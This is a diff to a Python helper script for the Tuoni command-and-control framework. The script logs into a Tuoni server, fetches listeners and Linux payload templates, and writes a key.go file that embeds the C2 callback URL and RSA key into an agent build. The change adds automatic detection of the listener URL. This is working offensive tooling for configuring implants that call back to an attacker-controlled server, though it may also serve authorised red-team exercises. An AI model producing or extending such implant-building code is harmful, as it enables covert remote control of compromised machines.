@@ -170,17 +170,43 @@ var rsaPubKeyDER = []byte{{
     print(f"[+] Wrote {out} ({len(der)} bytes key, C2={c2_url})")
 
 
-def pick_linux_listener(client: TuoniClient) -> int | None:
-    """Return the first listener ID, preferring Linux-compatible ones."""
+def _listener_url(item: dict) -> str | None:
+    """Extract the C2 URL from a listener object, trying common field shapes."""
+    # Direct URL field
+    for field in ("url", "uri", "address", "callbackUrl", "c2Url"):
+        if val := item.get(field):
+            return str(val)
+    # Reconstruct from protocol + host + port
+    host = item.get("host") or item.get("hostname") or item.get("ip")
+    port = item.get("port")
+    proto = str(item.get("protocol", item.get("type", "http"))).lower()
+    if "https" in proto:
+        proto = "https"
+    elif "http" in proto:
+        proto = "http"
+    else:
+        proto = "http"
+    if host and port:
+        return f"{proto}://{host}:{port}"
+    return None
+
+
+def pick_linux_listener(client: TuoniClient) -> tuple[int, str | None]:
+    """Return (listener_id, c2_url_or_None) for the first available listener."""
     listeners = client.get("/api/v1/listeners")
     if not listeners:
-        return None
+        return None, None
     if isinstance(listeners, dict):
-        return int(next(iter(listeners)))
+        key = next(iter(listeners))
+        item = listeners[key]
+        url = _listener_url(item) if isinstance(item, dict) else None
+        return int(key), url
     if isinstance(listeners, list) and listeners:
         item = listeners[0]
-        return int(item.get("id", item) if isinstance(item, dict) else item)
-    return None
+        if isinstance(item, dict):
+            return int(item.get("id", 0)), _listener_url(item)
+        return int(item), None
+    return None, None
 
 
 FALLBACK_LINUX_TEMPLATE = "shelldot.payload.linux-x64"
@@ -229,8 +255,8 @@ def main() -> None:
     parser.add_argument("--user", default="admin", help="Tuoni username (default: admin)")
     parser.add_argument("--pass", dest="password", default="tuoni",
                         help="Tuoni password (default: tuoni)")
-    parser.add_argument("--c2", default="http://CHANGE_ME:4444",
-                        help="C2 listener URL to embed in key.go (default: http://CHANGE_ME:4444)")
+    parser.add_argument("--c2", default=None,
+                        help="C2 listener URL to embed in key.go (auto-detected from Tuoni if omitted)")
     parser.add_argument("--out", default=None,
                         help="Output path for key.go (default: agent/jni/key.go relative to repo root)")
     args = parser.parse_args()
@@ -243,10 +269,20 @@ def main() -> None:
 
     # 1. Find a listener
     print("[*] Fetching listeners...")
-    listener_id = pick_linux_listener(client)
+    listener_id, detected_url = pick_linux_listener(client)
     if listener_id is None:
         die("No listeners found — create an HTTP listener in Tuoni first.")
     print(f"    Using listener {listener_id}")
+
+    # Resolve C2 URL: explicit flag > auto-detected from Tuoni > placeholder
+    c2_url = args.c2
+    if not c2_url:
+        if detected_url:
+            c2_url = detected_url
+            print(f"    Auto-detected C2 URL: {c2_url}")
+        else:
+            c2_url = "http://CHANGE_ME:4444"
+            print(f"    Warning: could not detect listener URL — using placeholder. Pass --c2 to override.")
 
     # 2. Find a Linux template
     print("[*] Fetching payload templates...")
@@ -303,9 +339,9 @@ def main() -> None:
         die(f"Key validation failed: {exc}")
 
     # 7. Write key.go
-    write_key_go(der, args.c2, out_path)
+    write_key_go(der, c2_url, out_path)
     print("[+] Done. Build with:")
-    print(f"    ./build.sh --c2 {args.c2} --tuoni {args.tuoni} --user {args.user} --pass PASSWORD")
+    print(f"    ./build.sh --c2 {c2_url} --tuoni {args.tuoni} --user {args.user} --pass PASSWORD")
 
 
 if __name__ == "__main__":
